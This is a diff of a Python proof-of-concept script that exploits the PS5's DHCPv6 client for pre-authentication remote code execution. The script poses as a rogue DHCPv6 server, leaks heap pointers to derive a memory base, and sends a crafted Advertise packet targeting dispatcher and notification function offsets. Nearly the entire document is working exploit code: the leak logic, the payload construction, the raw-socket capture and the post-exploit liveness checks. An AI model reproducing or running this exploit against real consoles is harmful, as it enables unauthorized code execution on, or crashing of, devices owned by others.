@@ -25,7 +25,7 @@ Advertisements: pip install scapy
 
 Usage:
     Linux:   sudo python3 poc.py --iface eth0
-    Windows: python poc.py --ifindex 2 --target-ip 10.77.0.2
+    Windows: python poc.py --ifindex 2
 
 Then trigger "Test Internet Connection" on the PS5.
 
@@ -33,7 +33,6 @@ Tested on PS5 firmware 13.20.
 """
 
 import argparse
-import os
 import select
 import socket
 import struct
@@ -227,18 +226,7 @@ def resolve_interface(iface, ifindex=None):
                    f'adapter index ({_ifindex}) — using scope ID for sockets')
     else:
         _ifname = iface
-        try:
-            _ifindex = socket.if_nametoindex(iface)
-        except OSError:
-            print(f'[-] Interface "{iface}" does not exist (configuration error).')
-            try:
-                names = sorted(name for _, name in socket.if_nameindex())
-                if names:
-                    print(f'    Available interfaces: {", ".join(names)}')
-            except OSError:
-                pass
-            print('    Fix the IFACE setting or pass --ifindex N.')
-            sys.exit(2)  # configuration error (do not retry)
+        _ifindex = socket.if_nametoindex(iface)
         _scopeid = _ifindex
         _scapy_iface = iface
 
@@ -274,7 +262,12 @@ def get_interface_ipv6():
     return None
 
 
+_mac_cache = None
+
 def get_mac_address():
+    global _mac_cache
+    if _mac_cache is not None:
+        return _mac_cache
     if IS_WINDOWS:
         for query in [
             f'(Get-NetAdapter | Where-Object InterfaceIndex -eq {_ifindex}).MacAddress',
@@ -286,18 +279,21 @@ def get_mac_address():
                     capture_output=True, text=True, timeout=5)
                 mac_str = r.stdout.strip().replace('-', ':')
                 if mac_str and len(mac_str) >= 17:
-                    return bytes.fromhex(mac_str.replace(':', ''))
+                    _mac_cache = bytes.fromhex(mac_str.replace(':', ''))
+                    return _mac_cache
             except Exception:
                 continue
         import uuid
-        return uuid.getnode().to_bytes(6, 'big')
+        _mac_cache = uuid.getnode().to_bytes(6, 'big')
+        return _mac_cache
     else:
         try:
             with open(f'/sys/class/net/{_ifname}/address') as f:
-                return bytes.fromhex(f.read().strip().replace(':', ''))
+                _mac_cache = bytes.fromhex(f.read().strip().replace(':', ''))
         except FileNotFoundError:
             import uuid
-            return uuid.getnode().to_bytes(6, 'big')
+            _mac_cache = uuid.getnode().to_bytes(6, 'big')
+        return _mac_cache
 
 
 def create_socket():
@@ -307,6 +303,7 @@ def create_socket():
     if IS_WINDOWS:
         ll_addr = get_interface_ipv6()
         if ll_addr:
+            # Strip %<zone> suffix — Python's bind takes scope as the 4th tuple element
             bare_addr = ll_addr.split('%')[0] if '%' in ll_addr else ll_addr
             vprint(f'  [SOCK] Binding [{bare_addr}]:{DHCP6_SERVER_PORT} '
                    f'scopeid={_scopeid}')
@@ -337,46 +334,21 @@ _raw_recv_sock = None
 def create_raw_receiver():
     """Create an AF_PACKET raw socket to receive DHCPv6 packets.
 
-    On Linux, host firewalls (UFW/ip6tables) silently drop multicast UDP
+    Linux ip6tables can silently drop multicast UDP destined
     to port 547 before it reaches a SOCK_DGRAM socket. AF_PACKET captures
-    at Layer 2, bypassing the firewall entirely.
+    at L2, below netfilter, so the drop never happens.
     """
     global _raw_recv_sock
-    if IS_WINDOWS or _ifname is None:
-        return None
+    if _raw_recv_sock is not None:
+        return
     try:
-        ETH_P_IPV6 = 0x86DD
         rs = socket.socket(socket.AF_PACKET, socket.SOCK_RAW,
-                           socket.htons(ETH_P_IPV6))
-        rs.bind((_ifname, ETH_P_IPV6))
+                           socket.htons(0x86DD))
+        rs.bind((_ifname, 0))
         _raw_recv_sock = rs
         vprint(f'  [SOCK] Raw AF_PACKET receiver on {_ifname} (bypasses firewall)')
-        return rs
-    except (OSError, PermissionError) as e:
+    except (OSError, AttributeError) as e:
         vprint(f'  [SOCK] AF_PACKET unavailable ({e}), using UDP only')
-        return None
-
-
-def _parse_raw_dhcp6(frame):
-    """Extract DHCPv6 payload and source IPv6 from a raw Ethernet frame.
-
-    Returns (data, src_ipv6) or (None, None) if not a DHCPv6 packet to port 547.
-    """
-    if len(frame) < 62:
-        return None, None
-    ethertype = struct.unpack('>H', frame[12:14])[0]
-    if ethertype != 0x86DD:
-        return None, None
-    next_hdr = frame[20]
-    if next_hdr != 17:
-        return None, None
-    src_ip = socket.inet_ntop(socket.AF_INET6, frame[22:38])
-    _sp, dp = struct.unpack('>HH', frame[54:58])
-    if dp != DHCP6_SERVER_PORT:
-        return None, None
-    udp_len = struct.unpack('>H', frame[58:60])[0]
-    data = frame[62:54 + udp_len]
-    return data, src_ip
 
 
 _ra_count = 0
@@ -458,9 +430,6 @@ def wait_msg(sock, types, timeout=30, ra_interval=0):
 
     If ra_interval > 0, re-send Router Advertisements every ra_interval
     seconds while waiting (keeps the PS5 trying DHCPv6).
-
-    On Linux, uses an AF_PACKET raw socket (if available) to bypass
-    host firewalls that drop multicast UDP to port 547.
     """
     deadline = time.time() + timeout
     next_ra = (time.time() + ra_interval) if ra_interval > 0 else None
@@ -471,46 +440,52 @@ def wait_msg(sock, types, timeout=30, ra_interval=0):
            f'{", raw" if use_raw else ""})')
     listen_socks = [_raw_recv_sock] if use_raw else [sock]
     while time.time() < deadline:
+        # Periodic RA resend
         if next_ra and time.time() >= next_ra:
             vprint(f'  [WAIT] No {type_names} yet — re-sending RA')
             send_ra()
             next_ra = time.time() + ra_interval
 
         rem = deadline - time.time()
+        if rem <= 0:
+            break
         if IS_WINDOWS:
-            sock.settimeout(min(rem, 1.0))
+            sock.settimeout(max(0.001, min(rem, 0.1)))
             try:
                 data, addr = sock.recvfrom(4096)
             except socket.timeout:
                 continue
             except OSError:
                 continue
-            src = addr[0] if isinstance(addr, tuple) else addr
         else:
-            ready, _, _ = select.select(listen_socks, [], [], min(rem, 1.0))
+            ready, _, _ = select.select(listen_socks, [], [], max(0.001, min(rem, 0.1)))
             if not ready:
                 continue
-            data = None
-            src = None
-            for rs in ready:
+            rs = ready[0]
+            try:
                 if use_raw and rs is _raw_recv_sock:
-                    try:
-                        frame = _raw_recv_sock.recv(65535)
-                    except OSError:
+                    frame = _raw_recv_sock.recv(65535)
+                    if len(frame) < 62:
                         continue
-                    data, src = _parse_raw_dhcp6(frame)
-                    if data is not None:
-                        break
+                    ethertype = struct.unpack('>H', frame[12:14])[0]
+                    if ethertype != 0x86DD:
+                        continue
+                    next_hdr = frame[20]
+                    if next_hdr != 17:
+                        continue
+                    src_ip = socket.inet_ntop(socket.AF_INET6, frame[22:38])
+                    _sp, dp = struct.unpack('>HH', frame[54:58])
+                    if dp != DHCP6_SERVER_PORT:
+                        continue
+                    udp_len = struct.unpack('>H', frame[58:60])[0]
+                    data = frame[62:54 + udp_len]
+                    addr = (src_ip, 0, 0, 0)
                 else:
-                    try:
-                        data, _, _, addr = sock.recvmsg(4096, 1024)
-                        src = addr[0] if isinstance(addr, tuple) else addr
-                        break
-                    except OSError:
-                        continue
-            if data is None:
+                    data, _, _, addr = sock.recvmsg(4096, 1024)
+            except OSError:
                 continue
 
+        src = addr[0] if isinstance(addr, tuple) else addr
         mt, txid, opts = parse_dhcp6(data)
         name = MSG_NAMES.get(mt, f'type={mt}')
         txid_hex = txid.hex() if txid else '???'
@@ -545,7 +520,7 @@ def load_offsets(fw_version):
     if fw_version not in FIRMWARE_OFFSETS:
         print(f'[-] Unknown firmware {fw_version}. '
               f'Known: {", ".join(FIRMWARE_OFFSETS)}')
-        sys.exit(2)  # configuration error (do not retry)
+        sys.exit(1)
     return FIRMWARE_OFFSETS[fw_version]
 
 
@@ -584,17 +559,7 @@ def extract_ia_addr(opts):
         pos += 4 + sl
     return None, 0, 0
 
-def derive_N_candidates(addr, pref, valid, fw):
-    """Return all 0x4000-aligned N candidates consistent with the fd/bk leak.
-
-    The original code assumed bk == N + buf_hdr exactly. On 13.00 the leak
-    consistently gives bk % 0x4000 == 0x1970 while buf_hdr % 0x4000 == 0x1148
-    (off by 0x828), so that assumption yields no aligned N at all. fd and bk
-    are two heap pointers 0xB68 apart; any aligned N that puts both offsets
-    inside [pool_start, pool_end] is possible. Order candidates by how close
-    bk's offset is to buf_hdr (the original assumption), so the most likely
-    base is tried first. The caller validates each candidate via the GOT leak.
-    """
+def derive_N(addr, pref, valid, fw):
     vprint(f'  [LEAK] Raw IA_ADDR bytes: {addr.hex()}')
     vprint(f'  [LEAK] Preferred lifetime (raw): 0x{pref:08x}  '
            f'Valid lifetime (raw): 0x{valid:08x}')
@@ -607,81 +572,52 @@ def derive_N_candidates(addr, pref, valid, fw):
 
     vprint(f'  [LEAK] fd = 0x{fd:016x}  bk = 0x{bk:016x}')
 
-    # Primary hypothesis: bk is exactly N + buf_hdr. Verified live on 13.00
-    # with gdb-known N: bk - N == 0x49970 == buf_hdr exactly.
-    primary = bk - fw['buf_hdr']
-    candidates = []
-    if fw['n_range'][0] <= primary <= fw['n_range'][1] and \
-       fw['pool_start'] <= fd - primary <= fw['pool_end']:
-        candidates.append(primary)
-        vprint(f'  [LEAK] primary: N=0x{primary:x}  '
-               f'fd_off=0x{fd - primary:x}  bk_off=0x{fw["buf_hdr"]:x}')
-
-    align = fw['n_align']
     n_lo, n_hi = fw['n_range']
-    # N must be aligned and fd - N and bk - N must both lie in the pool.
-    first = ((fd - fw['pool_end']) // align) * align
-    last = (fd - fw['pool_start']) // align * align
-    for N in range(first, last + 1, align):
+    align = fw['n_align']
+    ps = fw['pool_start']
+    pe = fw['pool_end']
+    std_hdr = fw['buf_hdr']
+
+    # Scan all aligned buf_hdr offsets where both bk and fd land in the pool.
+    remainder = bk % align
+    candidates = []
+    for buf_hdr in range(remainder, pe, align):
+        if buf_hdr < ps:
+            continue
+        N = bk - buf_hdr
         if not (n_lo <= N <= n_hi):
             continue
-        fd_off, bk_off = fd - N, bk - N
-        if fw['pool_start'] <= fd_off <= fw['pool_end'] and \
-           fw['pool_start'] <= bk_off <= fw['pool_end']:
-            candidates.append(N)
-    # If the primary is aligned it is the true base (bk == N + buf_hdr);
-    # otherwise fall back to aligned candidates by closeness, primary last.
-    aligned = sorted(dict.fromkeys(c for c in candidates if c != primary),
-                     key=lambda N: abs((bk - N) - fw['buf_hdr']))
-    if primary % align == 0:
-        candidates = [primary] + aligned
-    else:
-        candidates = aligned + ([primary] if primary in candidates else [])
-    for N in candidates:
-        vprint(f'  [LEAK] candidate: N=0x{N:x}  fd_off=0x{fd - N:x}  '
-               f'bk_off=0x{bk - N:x} (buf_hdr=0x{fw["buf_hdr"]:x})')
-    if not candidates:
-        vprint(f'  [LEAK] REJECT: no aligned N with fd/bk inside pool '
-               f'[0x{fw["pool_start"]:x}, 0x{fw["pool_end"]:x}]')
-    return candidates
+        fd_off = fd - N
+        if ps <= fd_off <= pe:
+            before = buf_hdr < std_hdr
+            dist = abs(buf_hdr - std_hdr)
+            candidates.append((before, dist, N, fd_off, buf_hdr))
 
+    if candidates:
+        candidates.sort()
+        for i, (bf, d, n, fo, bh) in enumerate(candidates):
+            tag = '*' if i == 0 else ' '
+            vprint(f'  [LEAK] {tag} candidate: N=0x{n:x}  buf_hdr=0x{bh:x}'
+                   f'  fd_off=0x{fo:x}  dist=0x{d:x}'
+                   f'{"  (before std)" if bf else ""}')
+        _, _, N, fd_off, buf_hdr = candidates[0]
+        if len(candidates) > 1:
+            print(f'  [LEAK] {len(candidates)} candidates — '
+                  f'picked buf_hdr=0x{buf_hdr:x} (dist=0x{candidates[0][1]:x})')
+        vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}'
+               f'  (buf_hdr=0x{buf_hdr:x})')
+        return N, buf_hdr
 
-def derive_hot(addr, pref, valid, fw):
-    """Return N = bk - (buf_hdr + n_align) if it is 0x4000-aligned and
-    plausible. poc.py fired the dispatcher exactly with this candidate
-    (bk_off = buf_hdr + 0x4000 == 0x4d970 on 13.00); leaks from other heap
-    states give an unaligned value and must be skipped."""
-    fd_lo = struct.unpack('<I', addr[12:16])[0]
-    fd_hi = struct.unpack('<I', struct.pack('>I', pref))[0]
-    fd = (fd_hi << 32) | fd_lo
-    bk_lo = struct.unpack('<I', struct.pack('>I', valid))[0]
-    bk = (fd_hi << 32) | bk_lo
-    hot = bk - (fw['buf_hdr'] + fw['n_align'])
-    if hot % fw['n_align'] != 0:
-        return None
-    if not (fw['n_range'][0] <= hot <= fw['n_range'][1]):
-        return None
-    if not (fw['pool_start'] <= fd - hot <= fw['pool_end']):
-        return None
-    if not (fw['pool_start'] <= bk - hot <= fw['pool_end']):
-        return None
-    return hot
-
-
-def derive_N(addr, pref, valid, fw):
-    candidates = derive_N_candidates(addr, pref, valid, fw)
-    if not candidates:
-        return None
-    vprint(f'  [LEAK] VALID: N=0x{candidates[0]:x} '
-           f'(+{len(candidates) - 1} further candidate(s))')
-    return candidates[0]
+    vprint(f'  [LEAK] REJECT: no candidate produced valid N '
+           f'(bk=0x{bk:x} fd=0x{fd:x})')
+    return None, 0
 
 
 # ─── Exchange 2: Code Execution ───────────────────────────────────
 
-def craft_exploit(N, txid, cid, iaid, message, fw):
+def craft_exploit(N, actual_buf_hdr, txid, cid, iaid, message, fw):
     TMR6 = N + fw['timer_mgr']
-    BUF  = N + fw['buf_recv']
+    BUF  = N + actual_buf_hdr + 0x28
     DISP = N + fw['dispatcher']
     FUNC = N + fw['sendnotif']
     STRUCT_PTR = BUF + DS_OFF
@@ -794,8 +730,6 @@ def main():
                              f'available: {", ".join(FIRMWARE_OFFSETS)})')
     parser.add_argument('--message', default='DHCPv6 RCE - Pre-Auth Network Only',
                         help='Notification message to display on PS5 screen')
-    parser.add_argument('--target-ip', default='10.77.0.2',
-                        help='PS5 IPv4 address for ping checks')
     parser.add_argument('-v', '--verbose', action='store_true',
                         help='Verbose output: log every packet, RA send, '
                              'leak derivation, and timing')
@@ -827,12 +761,6 @@ def main():
     vprint(f'  [NET] Interface: {_ifname} (index={_ifindex})')
     vprint(f'  [NET] Link-local IPv6: {ll or "NONE — this may prevent DHCPv6 binding"}')
     vprint(f'  [NET] Firmware offsets: {", ".join(f"{k}=0x{v:x}" if isinstance(v, int) else f"{k}={v}" for k, v in fw.items())}')
-
-    alive = ping_alive(args.target_ip)
-    if not alive:
-        print(f'  [!] Cannot ping {args.target_ip} — is the PS5 on?')
-    else:
-        vprint(f'  [NET] PS5 at {args.target_ip} responds to ping')
 
     sock, ifidx = create_socket()
 
@@ -903,7 +831,7 @@ def main():
             send_pkt(sock, cycle_pkt, rs, ifidx)
             continue
 
-        N = derive_N(addr, pref, valid, fw)
+        N, actual_buf_hdr = derive_N(addr, pref, valid, fw)
         if N is None:
             print(f'[!] Leak rejected — sending short Reply to cycle heap state')
             vprint(f'  [HEAP] Replying with 1s lease to free/realloc PS5 buffers')
@@ -932,7 +860,7 @@ def main():
         return 1
 
     # ── Exchange 2: Code Execution ─────────────────────────────────
-    print(f'\n[*] Preparing exploit payload (N=0x{N:x})...')
+    print(f'\n[*] Preparing exploit payload (N=0x{N:x}, buf=N+0x{actual_buf_hdr + 0x28:x})...')
 
     for attempt in range(8):
         if attempt == 2:
@@ -951,7 +879,7 @@ def main():
         iaid = extract_iaid(opts.get(OPT_IA_NA, b''))
         print(f'[+] Got Solicit from {src}')
 
-        pkt = craft_exploit(N, txid, cid, iaid, args.message, fw)
+        pkt = craft_exploit(N, actual_buf_hdr, txid, cid, iaid, args.message, fw)
         vprint(f'  [SEND] Exploit Advertise ({len(pkt)}B) to {src}')
         vprint(f'  [SEND] Payload targets: timer_mgr=N+0x{fw["timer_mgr"]:x}, '
                f'dispatcher=N+0x{fw["dispatcher"]:x}, '
@@ -962,14 +890,15 @@ def main():
         wait_msg(sock, [DHCP6_REQUEST], timeout=3)
 
         print(f'[*] Checking system stability...')
+        ping_target = f'{src.split("%")[0]}%{_ifname}'
         time.sleep(2)
-        alive = ping_alive(args.target_ip)
+        alive = ping_alive(ping_target)
         print(f'[*] System {"ALIVE" if alive else "DEAD"} at +2s')
 
         if alive:
             for t in [5, 10]:
                 time.sleep(3)
-                a = ping_alive(args.target_ip, timeout=1)
+                a = ping_alive(ping_target, timeout=1)
                 print(f'[*] System {"ALIVE" if a else "DEAD"} at +{t}s')
                 if not a:
                     break
